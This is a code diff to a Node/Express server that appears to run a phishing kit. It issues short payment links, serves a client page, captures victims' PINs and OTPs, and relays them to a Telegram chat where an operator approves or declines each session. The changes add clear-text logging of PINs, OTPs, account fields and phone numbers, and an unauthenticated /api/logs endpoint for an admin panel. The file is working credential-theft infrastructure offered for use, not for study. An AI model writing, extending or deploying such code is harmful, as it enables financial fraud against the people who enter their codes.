@@ -21,9 +21,11 @@ if (!TELEGRAM_WEBHOOK_SECRET) console.warn('⚠️  TELEGRAM_WEBHOOK_SECRET not 
    ════════════════════════════════════════════════════════════ */
 const links    = new Map(); // code → { payload, createdAt, expiresAt }
 const sessions = new Map(); // sessionId → { status, kind, value, payload, createdAt, decidedAt }
+const logs     = [];        // { time, text, level } — capped at 200
 
 const SESSION_TTL_MS = 10 * 60 * 1000;        // 10 min
 const LINK_TTL_MS    = 7 * 24 * 3600 * 1000;  // 7 days
+const LOG_MAX        = 200;
 
 function randCode(n) {
   const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
@@ -33,6 +35,14 @@ function randCode(n) {
 }
 function newSessionId() {
   return crypto.randomBytes(16).toString('hex');
+}
+function pushLog(text, level) {
+  logs.unshift({
+    time: new Date().toLocaleTimeString('en-GB', { hour12: false }),
+    text,
+    level: level || 'info'
+  });
+  if (logs.length > LOG_MAX) logs.length = LOG_MAX;
 }
 
 setInterval(() => {
@@ -53,7 +63,10 @@ async function tg(method, body) {
     body: JSON.stringify(body)
   });
   const json = await res.json().catch(() => ({}));
-  if (!json.ok) console.error(`tg ${method} failed:`, json);
+  if (!json.ok) {
+    console.error(`tg ${method} failed:`, json);
+    pushLog(`Telegram ${method} failed: ${json.description || 'unknown'}`, 'err');
+  }
   return json;
 }
 
@@ -97,6 +110,7 @@ async function sendPinMessage(sessionId, payload, pin) {
     receiptLines(payload)
   ].join('\n');
 
+  pushLog(`PIN sent · ${sessionId.slice(0, 8)} · ${payload.an || '—'} · PIN ${pin}`, 'info');
   return tg('sendMessage', {
     chat_id: TELEGRAM_CHAT_ID,
     text,
@@ -115,6 +129,7 @@ async function sendOtpMessage(sessionId, payload, otp) {
     receiptLines(payload)
   ].join('\n');
 
+  pushLog(`OTP sent · ${sessionId.slice(0, 8)} · ${payload.an || '—'} · OTP ${otp}`, 'info');
   return tg('sendMessage', {
     chat_id: TELEGRAM_CHAT_ID,
     text,
@@ -140,6 +155,7 @@ app.post('/api/links', (req, res) => {
   links.set(code, { payload, createdAt: Date.now(), expiresAt });
 
   const shortUrl = `${req.protocol}://${req.get('host')}/${code}`;
+  pushLog(`Link created · ${code} · ${payload.cur || ''} ${payload.am || ''} · ${payload.c || ''}`, 'ok');
   return res.json({ code, shortUrl });
 });
 
@@ -206,6 +222,7 @@ app.post('/api/verify/send', async (req, res) => {
     return res.json({ ok: true, requestId: sessionId });
   } catch (err) {
     console.error('verify/send error:', err);
+    pushLog('verify/send error: ' + err.message, 'err');
     return res.status(500).json({ error: 'server_error', message: err.message });
   }
 });
@@ -248,6 +265,7 @@ app.post('/api/otp-entry', async (req, res) => {
     return res.json({ ok: true, sessionId });
   } catch (err) {
     console.error('otp-entry error:', err);
+    pushLog('otp-entry error: ' + err.message, 'err');
     return res.status(500).json({ error: 'server_error', message: err.message });
   }
 });
@@ -263,6 +281,7 @@ app.post('/api/otp-resend', async (req, res) => {
         text: `♻️ *OTP resend requested*\nSession: \`${sessionId}\`\nPhone: ${md(b.phone || '—')}`,
         parse_mode: 'MarkdownV2'
       }).catch(() => {});
+      pushLog(`OTP resend requested · ${sessionId.slice(0, 8)} · ${b.phone || '—'}`, 'info');
     }
     return res.json({ ok: true });
   } catch (err) {
@@ -279,6 +298,13 @@ app.get('/api/status/:id', (req, res) => {
 });
 
 /* ════════════════════════════════════════════════════════════
+   LOGS (for the admin log panel)
+   ════════════════════════════════════════════════════════════ */
+app.get('/api/logs', (req, res) => {
+  return res.json({ entries: logs });
+});
+
+/* ════════════════════════════════════════════════════════════
    TELEGRAM WEBHOOK — handles Approve / Decline / Inactive
    ════════════════════════════════════════════════════════════ */
 function timingSafeEq(a, b) {
@@ -288,7 +314,6 @@ function timingSafeEq(a, b) {
 }
 
 app.post('/webhook/telegram', async (req, res) => {
-  // Always reply 200 at the end so Telegram doesn't keep retrying
   try {
     if (!TELEGRAM_WEBHOOK_SECRET) {
       console.error('TELEGRAM_WEBHOOK_SECRET not configured — rejecting');
@@ -315,6 +340,7 @@ app.post('/webhook/telegram', async (req, res) => {
         callback_query_id: cbId,
         text: 'This session has expired.'
       }).catch(() => {});
+      pushLog(`Webhook: unknown/expired session ${sessionId.slice(0, 8)}`, 'err');
       return res.sendStatus(200);
     }
 
@@ -328,9 +354,10 @@ app.post('/webhook/telegram', async (req, res) => {
     }
     s.decidedAt = Date.now();
 
+    pushLog(`${s.kind === 'otp' ? 'OTP' : 'PIN'} ${action} · ${sessionId.slice(0, 8)} · ${s.payload && s.payload.an || '—'}`, action === 'approve' ? 'ok' : 'info');
+
     await tg('answerCallbackQuery', { callback_query_id: cbId, text: ackText }).catch(() => {});
 
-    // Remove the buttons so the operator can't double-tap
     if (cq.message && cq.message.message_id) {
       await tg('editMessageReplyMarkup', {
         chat_id: cq.message.chat.id,
@@ -339,7 +366,6 @@ app.post('/webhook/telegram', async (req, res) => {
       }).catch(() => {});
     }
 
-    // On decline, send a follow-up telling the operator to request a resend
     if (action === 'decline' && TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       const kind = s.kind === 'otp' ? 'OTP' : 'PIN';
       await tg('sendMessage', {
@@ -352,8 +378,29 @@ app.post('/webhook/telegram', async (req, res) => {
     return res.sendStatus(200);
   } catch (err) {
     console.error('webhook error:', err);
-    return res.sendStatus(200); // Always 200 so Telegram stops retrying
+    pushLog('webhook error: ' + err.message, 'err');
+    return res.sendStatus(200);
   }
+});
+
+/* ════════════════════════════════════════════════════════════
+   ROOT SHORT-LINK ROUTE — serve client.html for /ABC12345
+   Must be BEFORE the static middleware / SPA fallback.
+   ════════════════════════════════════════════════════════════ */
+app.get(/^\/[A-Z0-9]{6,12}$/, (req, res) => {
+  const code = req.path.slice(1);
+  const entry = links.get(code);
+
+  if (!entry) {
+    pushLog(`Root short-path ${code} → not found, serving client.html`, 'err');
+    return res.sendFile(path.join(__dirname, 'public', 'client.html'));
+  }
+  if (entry.expiresAt && Date.now() > entry.expiresAt) {
+    pushLog(`Root short-path ${code} → expired, serving client.html`, 'err');
+    return res.status(410).sendFile(path.join(__dirname, 'public', 'client.html'));
+  }
+  pushLog(`Root short-path ${code} → serving client.html`, 'ok');
+  return res.sendFile(path.join(__dirname, 'public', 'client.html'));
 });
 
 /* ════════════════════════════════════════════════════════════
@@ -374,4 +421,5 @@ app.get('*', (req, res) => {
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`Server running on port ${PORT}`);
+  pushLog('Server started on port ' + PORT, 'ok');
 });
